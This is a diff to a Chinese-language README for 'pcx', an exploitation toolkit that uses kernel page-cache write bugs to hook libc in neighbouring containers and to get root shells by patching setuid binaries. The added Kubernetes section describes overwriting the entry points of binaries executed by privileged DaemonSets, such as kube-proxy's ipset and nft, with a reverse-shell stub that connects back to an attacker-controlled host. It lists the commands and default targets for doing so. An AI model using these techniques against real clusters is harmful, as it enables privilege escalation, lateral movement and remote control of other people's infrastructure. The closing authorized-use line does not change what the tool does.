@@ -33,12 +33,14 @@ sh build.sh
 ./pcx inject  [--lhost IP] [--lport 4444] [--max 254] [--backend auto|dirtywrap|afalg|dirtyfrag]
 ./pcx restore [--backend auto|dirtywrap|afalg|dirtyfrag] [--clean CLEAN_LIBC]
 ./pcx lpe     [--target PATH] [--backend auto|dirtywrap|afalg|dirtyfrag] [--no-exec] [--restore]
+./pcx k8s     [--target PATH]... [--lhost IP] [--lport 4444] [--max 16] [--backend auto|dirtywrap|afalg|dirtyfrag] [--restore]
 ```
 
 - `probe`：只读探测 libc 布局和各后端是否可用（dirtywrap = CVE-2026-145930，afalg = CVE-2026-31431，dirtyfrag = CVE-2026-43284）。
 - `inject`：先起监听，再写入钩子并进入控制台。`--backend auto` 默认顺序 dirtywrap → afalg → dirtyfrag。`--max` 是同时保留的会话上限，超出的连接会被立刻关闭，不影响对方容器里的服务。
 - `restore`：把原始 `read()` 代码写回去，清零 cave。
 - `lpe`：原来三个漏洞的本地提权用法。找当前容器内可读的 setuid-root ELF（默认 /bin/su、/usr/bin/su、passwd、mount 等，或 `--target` 指定），把入口点前 34 字节改成 `setuid(0); execve("/bin/sh")` 并以 setuid 身份执行，得到 root shell；shell 退出后自动把原始字节写回并删除备份。`--no-exec` 只改页缓存不执行，`--restore` 手动还原。
+- `k8s`：针对 Kubernetes 特权 DaemonSet 的横向；把共享镜像层里特权组件会执行的二进制入口点改成反弹 shell，等它执行时连回管理端，退出时自动还原。详见下面 Kubernetes 一节。
 
 `inject` 的控制台命令：
 
@@ -52,11 +54,28 @@ quit                 退出（退出前自动还原 read() 代码）
 
 `quit` / `exit`、Ctrl+C（SIGINT）和 SIGTERM 都会在退出前自动 `restore` 并删除备份；也可以先用 `unhook` 提前还原。
 
+## Kubernetes（k8s）
+
+思路参考 [Percivalll/Copy-Fail-CVE-2026-31431-Kubernetes-PoC](https://github.com/Percivalll/Copy-Fail-CVE-2026-31431-Kubernetes-PoC)：特权 DaemonSet（kube-proxy、监控 agent、CNI 等）的镜像如果和你的 pod 共用镜像层，它周期执行的二进制就在共享 page cache 里。
+
+```sh
+./pcx k8s --lhost <攻击 pod IP> --lport 4444 [--target PATH]... [--backend auto|dirtywrap|afalg|dirtyfrag]
+./pcx k8s --restore
+```
+
+- 默认目标：`/usr/sbin/ipset`、`/usr/sbin/nft`、`/usr/sbin/xtables-legacy-multi`、`/usr/sbin/xtables-nft-multi`（kube-proxy 按 ipvs / iptables 模式调用）；`--target` 可指定特权 DaemonSet 会执行的其他 ELF 二进制，可重复。
+- 做法是把目标 ELF 入口点前 247 字节改成反弹 shell stub（连接 `--lhost:--lport` 并发送 hostname 标签），特权 DaemonSet 下一次执行该二进制时以它的权限运行并连回；管理端照常显示会话和 `[PRIVILEGED]` 标记，支持 `list` / `target` / `exec` / `unhook`。
+- 三个写后端都可用，不依赖 AF_ALG（原项目用 Copy Fail，本机 algif_aead 被禁时可以走 dirtywrap / dirtyfrag）。
+- `quit` / `exit` / Ctrl+C 会自动恢复所有目标原始字节并删除备份；也可以 `--restore` 手动还原。
+- 前提：攻击容器的镜像需要和被攻击的特权 DaemonSet 共用含这些二进制的镜像层（例如都 `FROM` 同一个基础镜像）；目标是 ELF64 x86-64；kube-proxy 只有 ipvs 模式才调用 ipset，iptables 模式调用 xtables/nft，建议按集群实际调用传入 `--target`。
+- 这里做的是入口点替换 + 反弹 shell；原项目那种挂载宿主盘写 marker 的静态 ELF payload 可以替换 `revshell.S` 或自行扩展。
+
 ## 文件
 
 | 文件 | 说明 |
 | --- | --- |
 | `hook.S` | 写进 libc cave 的 `read()` 钩子（329 字节） |
+| `revshell.S` | k8s 模块的反向 shell stub（247 字节，入口点覆盖） |
 | `pcx.c` | 主程序：ELF 解析、prologue 识别、写后端、备份/恢复、会话管理 |
 | `dirtyfrag_write4.c/.h` | Dirty Frag (CVE-2026-43284) 的 xfrm ESP 4 字节页缓存写实现 |
 | `build.sh` | 用 `as` + `objcopy` 生成 `hook_blob.h`，再静态编译 |
@@ -119,5 +138,6 @@ dirtyfrag 后端单独用干净镜像层测过：攻击容器 `--security-opt se
 - CVE-2026-43284 / CVE-2026-43500 原始分析与 PoC：[V4bel/dirtyfrag](https://github.com/V4bel/dirtyfrag)
 - CVE-2026-31431：Copy Fail（[copy.fail](https://copy.fail/)）
 - CVE-2026-145930：Dirty Wrap（[agus.red/DirtyWrap](https://agus.red/DirtyWrap)，代码 [AgusNicco/DirtyWrap](https://github.com/AgusNicco/DirtyWrap)）
+- k8s 特权 DaemonSet 场景与 kube-proxy 目标二进制：[Percivalll/Copy-Fail-CVE-2026-31431-Kubernetes-PoC](https://github.com/Percivalll/Copy-Fail-CVE-2026-31431-Kubernetes-PoC)
 
 仅限在授权环境中使用。
